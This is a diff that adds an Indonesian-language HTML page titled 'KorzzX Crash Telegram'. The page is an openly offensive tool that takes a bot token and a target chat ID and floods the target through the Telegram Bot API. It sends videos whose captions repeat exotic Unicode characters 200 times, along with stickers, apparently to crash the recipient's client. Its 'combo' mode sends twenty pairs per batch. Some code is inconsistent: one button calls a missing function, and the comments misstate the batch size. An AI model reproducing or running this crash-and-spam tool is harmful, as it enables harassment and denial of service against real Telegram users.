@@ -1,0 +1,210 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>KorzzX Crash Telegram</title>
+<style>
+/* Background dan Font */
+body {
+  font-family: 'Arial', sans-serif;
+  margin: 0;
+  padding: 0;
+  background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+  color: #fff;
+}
+
+/* Container Card */
+.container {
+  max-width: 600px;
+  margin: 30px auto;
+  background: rgba(20, 20, 30, 0.9);
+  padding: 25px;
+  border-radius: 16px;
+  box-shadow: 0 0 30px rgba(128, 0, 255, 0.7);
+  border: 2px solid rgba(128, 0, 255, 0.5);
+}
+
+/* Judul */
+h2 {
+  text-align: center;
+  color: #ff6aff;
+  margin-bottom: 20px;
+  text-shadow: 0 0 10px #ff6aff;
+}
+
+/* Label & Input */
+label {
+  font-weight: bold;
+  display: block;
+  margin-top: 12px;
+  color: #fff;
+}
+input {
+  width: 100%;
+  padding: 10px;
+  margin-top: 6px;
+  border-radius: 12px;
+  border: 1px solid #555;
+  background: #1a1a2e;
+  color: #fff;
+  font-size: 14px;
+}
+
+/* Tombol */
+button {
+  width: 100%;
+  padding: 12px;
+  margin-top: 15px;
+  border: none;
+  border-radius: 12px;
+  font-weight: bold;
+  cursor: pointer;
+  background: linear-gradient(90deg, #9d00ff, #ff00ff);
+  color: white;
+  font-size: 16px;
+  box-shadow: 0 0 15px #ff00ff, 0 0 25px #9d00ff inset;
+  transition: all 0.3s ease;
+}
+button:hover {
+  box-shadow: 0 0 25px #ff00ff, 0 0 35px #9d00ff inset;
+  transform: scale(1.05);
+}
+
+/* Log */
+#log {
+  border: 1px solid #555;
+  padding: 12px;
+  height: 220px;
+  overflow-y: auto;
+  margin-top: 15px;
+  background: #1a1a2e;
+  font-size: 14px;
+  border-radius: 12px;
+}
+.success { color: #00ff88; }
+.error { color: #ff4d4d; }
+</style>
+</head>
+<body>
+<div class="container">
+<h2>KorzzX Crash Telegram</h2>
+
+<label>Token Bot:</label>
+<input type="text" id="tokenInput" placeholder="Masukkan token bot">
+
+<label>ID Target:</label>
+<input type="text" id="chatId" placeholder="Masukkan ID target">
+
+<label>Count Spam:</label>
+<input type="number" id="count" value="1" min="1">
+
+<label>Delay antar pesan (ms):</label>
+<input type="number" id="delay" value="1000" min="100">
+
+<hr style="border-color:#555;">
+
+<h3>Crash hax Ui Video</h3>
+<button onclick="spamVideo()">Crash hax Ui Video</button>
+
+<hr style="border-color:#555;">
+
+<h3>Crash Sticker</h3>
+<button onclick="spamSticker()">Crash Sticker</button>
+
+<hr style="border-color:#555;">
+
+<h3>Crash Combo Ui x Sticker</h3>
+<button onclick="spamCombo()">Crash Combo Ui x Sticker</button>
+
+<hr style="border-color:#555;">
+
+<h3>Log Pengiriman</h3>
+<div id="log"></div>
+</div>
+
+<script>
+// Fixed URLs & File ID
+const videoUrl = "https://files.catbox.moe/ddrcxp.mp4";
+const videoCaption = "𑇂𑆵𑆴𑆿ꦽ".repeat(200); // <=1024 karakter
+const stickerId = "CAACAgIAAxkBAAE63u5owUCOJ51XWrMvDAmfvFQUG8okXgACX24AAkFimEhskOf27E7QezYE";
+
+// Delay helper
+function delay(ms){ return new Promise(resolve=>setTimeout(resolve,ms)); }
+
+// Log helper
+function logMessage(msg,type=''){
+  const log=document.getElementById('log');
+  const p=document.createElement('p');
+  p.innerText=msg;
+  if(type==='success') p.classList.add('success');
+  if(type==='error') p.classList.add('error');
+  log.appendChild(p);
+  log.scrollTop=log.scrollHeight;
+}
+
+// Spam Video
+async function spamVideo(){
+  const token = document.getElementById('tokenInput').value.trim();
+  const chatId = document.getElementById('chatId').value.trim();
+  const count = parseInt(document.getElementById('count').value);
+  const delayMs = parseInt(document.getElementById('delay').value);
+  if(!token || !chatId){ alert("Token dan ID target wajib diisi!"); return; }
+
+  logMessage(`⏳ Memulai pengiriman video ${count} kali...`);
+  for(let i=0;i<count;i++){
+    try{
+      const res = await fetch(`https://api.telegram.org/bot${token}/sendVideo`,{
+        method:"POST",
+        headers:{"Content-Type":"application/json"},
+        body:JSON.stringify({chat_id:chatId, video:videoUrl, caption:videoCaption})
+      });
+      const data = await res.json();
+      if(data.ok){ logMessage(`✅ Video terkirim (${i+1}/${count})`,'success'); }
+      else{ logMessage(`❌ Gagal mengirim video: ${data.description}`,'error'); }
+    }catch(err){ logMessage(`❌ Error koneksi: ${err}`,'error'); }
+    await delay(delayMs);
+  }
+  logMessage(`🎉 Pengiriman video selesai!`);
+}
+
+// Spam Sticker
+async function spamCombo(){
+  const token = document.getElementById('tokenInput').value.trim();
+  const chatId = document.getElementById('chatId').value.trim();
+  const count = parseInt(document.getElementById('count').value); // jumlah iterasi
+  const delayMs = parseInt(document.getElementById('delay').value); // delay per batch
+  if(!token || !chatId){ alert("Token dan ID target wajib diisi!"); return; }
+
+  logMessage(`⏳ Memulai pengiriman combo ${count} batch, masing-masing 10 pesan...`);
+
+  for(let i=0;i<count;i++){
+    for(let j=0;j<20;j++){ // kirim 10 pesan per iterasi
+      try{
+        const resVideo = await fetch(`https://api.telegram.org/bot${token}/sendVideo`,{
+          method:"POST",
+          headers:{"Content-Type":"application/json"},
+          body:JSON.stringify({chat_id:chatId, video:videoUrl, caption:videoCaption})
+        });
+        const dataVideo = await resVideo.json();
+        if(dataVideo.ok){ logMessage(`Video Batch ${i+1}, Pesan ${j+1}`,'success'); }
+        else{ logMessage(`❌ Gagal mengirim video: ${dataVideo.description}`,'error'); }
+
+        const resSticker = await fetch(`https://api.telegram.org/bot${token}/sendSticker`,{
+          method:"POST",
+          headers:{"Content-Type":"application/json"},
+          body:JSON.stringify({chat_id:chatId, sticker:stickerId})
+        });
+        const dataSticker = await resSticker.json();
+        if(dataSticker.ok){ logMessage(`Sticker Batch ${i+1}, Pesan ${j+1}`,'success'); }
+        else{ logMessage(`❌ Gagal mengirim sticker: ${dataSticker.description}`,'error'); }
+
+      }catch(err){ logMessage(`❌ Error koneksi: ${err}`,'error'); }
+    }
+    await delay(delayMs); // delay antar batch 10 pesan
+  }
+  logMessage(`🎉 Pengiriman combo selesai!`);
+}
+</script>
+</body>
+</html>
